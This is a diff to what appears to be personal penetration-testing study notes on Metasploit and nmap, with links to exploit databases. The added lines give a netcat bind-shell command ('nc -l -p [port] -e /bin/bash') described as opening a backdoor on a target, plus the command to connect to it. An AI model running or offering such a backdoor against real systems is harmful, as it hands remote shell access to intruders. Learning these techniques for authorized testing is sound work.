@@ -36,7 +36,12 @@ Initialize the framework and console via:
 Use the `-sV` flag for nmap scans  
   
 [https://www.cvedetails.com/](https://www.cvedetails.com/) contains a bunch of info about exploits, which can be filtered for Metasploit modules  
-[https://www.rapid7.com/db/?type=metasploit](https://www.rapid7.com/db/?type=metasploit) Database of metasploit modules.
+[https://www.rapid7.com/db/?type=metasploit](https://www.rapid7.com/db/?type=metasploit) Database of metasploit modules.  
+
+`nc -l -p [port] -e /bin/bash`  
+in order to open a backdoor on the target  
+`nc [targetIP] [targetPort]`  
+in order to connect to the target  
   
 ### Screenshots
 ![]()
